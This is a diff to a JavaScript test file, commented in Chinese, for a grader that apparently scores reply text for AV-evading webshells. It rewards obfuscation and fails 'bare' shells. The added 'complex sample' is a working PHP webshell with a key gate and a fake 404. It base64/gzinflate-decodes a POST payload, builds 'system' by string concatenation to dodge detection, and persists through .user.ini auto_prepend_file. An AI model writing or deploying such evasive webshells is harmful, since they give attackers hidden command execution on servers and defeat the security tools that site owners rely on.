@@ -78,6 +78,25 @@ assert.ok(weak.reasons.some((r) => r.includes('免杀构造')), '应提示构造
 
 assert.equal(detectLang('<?php echo 1;'), 'php');
 assert.equal(detectLang('<% out.print(1); %>'), 'jsp');
+assert.equal(detectLang('<%@ Page Language="C#" %><% Response.Write(1); %>'), 'aspx');
 assert.equal(extractCode(phpGood).fenced, true);
 
-console.log('shellcheck: 8/8 通过（免杀PHP/JSP通过 · 裸马/无围栏/占位/括号/构造不足失败 · 语言识别）');
+// 复杂样本：构造多、四层齐（落地层从回复文本里识别）
+const complex = checkWebshell([
+  '落地用 .user.ini 的 auto_prepend_file。',
+  '```php',
+  '<?php',
+  '$k = $_POST["k"] ?? "";',
+  'if (!hash_equals("LAB", $k)) { http_response_code(404); exit; }',
+  '$raw = base64_decode($_POST["d"] ?? "");',
+  '$cmd = @gzinflate($raw);',
+  '$fn = "sys" . "tem";',
+  'if (function_exists($fn)) { call_user_func($fn, $cmd); }',
+  '$tmp = tempnam(sys_get_temp_dir(), "x"); include $tmp;',
+  '```',
+].join('\n'));
+assert.equal(complex.ok, true, `复杂样本应通过：${complex.reasons.join('；')}`);
+assert.ok(complex.score >= 6, `构造数应 ≥6，实际 ${complex.score}`);
+assert.equal(complex.coverage, 4, '四层应齐（语法/构造/传输/落地）');
+
+console.log('shellcheck: 9/9 通过（免杀PHP/JSP通过 · 裸马/无围栏/占位/括号/构造不足失败 · 语言识别 · 复杂样本 8 构造 4 层）');
